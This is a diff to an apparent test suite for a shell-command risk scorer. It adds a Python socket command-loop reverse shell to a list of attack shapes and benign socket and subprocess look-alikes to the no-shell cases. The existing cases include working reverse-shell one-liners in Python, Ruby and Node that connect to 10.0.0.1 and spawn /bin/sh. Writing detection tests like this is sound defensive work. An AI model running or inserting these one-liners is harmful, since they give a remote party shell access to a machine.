@@ -30,6 +30,9 @@ def _score(argv: list[str], cwd: str = "/srv") -> tuple[int, set[str]]:
     (["python3", "-c", "import socket,os,pty;s=socket.socket();s.connect(('10.0.0.1',9));"
                        "[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn('/bin/sh')"],
      "SCRIPT_SOCKET_SHELL", 90),
+    (["python3", "-c", "import socket,subprocess;s=socket.socket();s.connect(('10.0.0.1',9))\n"
+                       "while 1: s.send(subprocess.getoutput(s.recv(999).decode()).encode())"],
+     "SCRIPT_SOCKET_SHELL", 90),
     (["ruby", "-rsocket", "-e", "f=TCPSocket.open('10.0.0.1',9).to_i;exec sprintf('/bin/sh -i "
                                 "<&%d >&%d',f,f)"], "SCRIPT_SOCKET_SHELL", 90),
     (["node", "-e", "var n=require('net'),c=require('child_process').spawn('/bin/sh',[]);"
@@ -68,6 +71,10 @@ def test_attack_shapes(argv: list[str], rule: str, minimum: int) -> None:
     ["bash", "-c", f"echo > {T}/127.0.0.1/8080 && echo up"],          # port probe, no shell
     ["python3", "-c", "import socket; socket.create_connection(('example.com', 443))"],
     ["python3", "-c", "import subprocess; subprocess.run(['ls', '-l'])"],
+    ["python3", "-c", "import socket,subprocess\na,b=socket.socketpair()\n"      # no network
+                      "subprocess.run(['bash','-c','echo x'],stdin=b,stdout=b)"],
+    ["python3", "-c", "import socket,subprocess;s=socket.socket();s.bind(('127.0.0.1',0));"
+                      "subprocess.run(['npm','start','--port',str(s.getsockname()[1])])"],
     ["python3", "-c", "import base64; print(base64.b64decode('aGk='))"],
     ["bash", "-c",
      "curl -fsSL https://example.com/a.tar.gz -o /tmp/a.tar.gz && tar xf /tmp/a.tar.gz"],
